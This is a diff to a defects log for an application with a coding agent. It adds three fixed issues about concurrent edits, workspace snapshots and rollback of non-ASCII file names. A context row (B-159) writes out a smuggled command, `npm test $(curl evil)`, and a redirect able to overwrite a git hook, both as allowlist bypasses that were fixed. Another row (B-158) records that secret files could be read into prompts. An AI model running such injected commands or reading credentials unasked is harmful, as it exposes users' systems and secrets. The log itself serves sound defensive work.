@@ -21,11 +21,11 @@ UX · **P3** polish. Every issue has an ID; `Status` is updated as phases land.
   The largest missing pieces are the Anthropic provider, chat branching and attachments, the real terminal and
   per-hunk review, the WebGL code graph, and the orchestrated research pipeline.
 
-**Status (2026-11-01).** 160 defects are logged (B-001 – B-160). B-131 – B-136 were found while building the
+**Status (2026-11-01).** 163 defects are logged (B-001 – B-163). B-131 – B-136 were found while building the
 owner's review of 2026-10-30 (ADR-040 – ADR-042), and B-137 – B-144 in its live runs with the owner's Tavily key,
 on OpenRouter and on a local `qwen3.5:2b`. B-145 is a set of dependency advisories published since the last audit.
-B-146 – B-150 were found reviewing the code map on a real repository (ADR-044), and B-151 – B-160 in the first
-evaluation of the coding agent and in Phase 1 of its plan (ADR-045 – ADR-048). All are fixed except:
+B-146 – B-150 were found reviewing the code map on a real repository (ADR-044), and B-151 – B-163 in the first
+evaluation of the coding agent and in Phase 1 of its plan (ADR-045 – ADR-049). All are fixed except:
 
 - B-029, the LICENSE, which is the owner's decision.
 - B-114 and B-145's Pillow, an accepted exception that no code path reaches, until fastembed allows Pillow 13.
@@ -470,6 +470,9 @@ by a test that failed before the fix, or, for B-089, in the production build.
 | B-158 | P1 | Coding agent | `.env` and private keys could be read or searched into the prompt, the stored history and, on a cloud model, off this machine, with no question asked. | Reading `tools/code/read_file.py` against the design document | `test_protected_paths.py` | Fixed (2026-11-01, ADR-047): reading asks, in every mode, and search leaves them out. |
 | B-159 | P1 | Coding agent | The allowlist split only on chain operators, so `npm test $(curl evil)` and `pytest > ../../x` passed as `npm test` and `pytest`, and a redirect could write `.git/hooks/pre-commit`. | Reading `tools/code/policy.py` against the design document | `test_command_policy.py` | Fixed (2026-11-01, ADR-048). |
 | B-160 | P2 | Coding agent | Every command on the local sandbox asked a network question: two prompts per command, even in Full auto. | Reading `tools/code/run_command.py` against the design document | `test_command_policy.py` | Fixed (2026-11-01, ADR-048): only a command that may need the network asks. |
+| B-161 | P2 | Coding agent | Two conversations could run in one folder at once, and overwrite each other's edits. | Reading `run_registry.py` against the design document | `test_turn_snapshots.py` | Fixed (2026-11-01, ADR-049). |
+| B-162 | P2 | Coding agent | The whole workspace was snapshotted before every turn, even a plain question, for up to two minutes before the first token, with no file size limit and no pruning. | Reading `ws.py` and `checkpoints.py` against the design document | `test_turn_snapshots.py` | Fixed (2026-11-01, ADR-049): taken before the first change, 50 MB per file, newest 100 kept. |
+| B-163 | P1 | Coding agent | Rolling back failed for any file with a non-ASCII name: git quoted the name in its output, and the quoted form named no file. | Randomized rollback test | `test_turn_snapshots.py` | Fixed (2026-11-01, ADR-049): names are read NUL-separated. |
 
 ## 6. Spec gaps
 
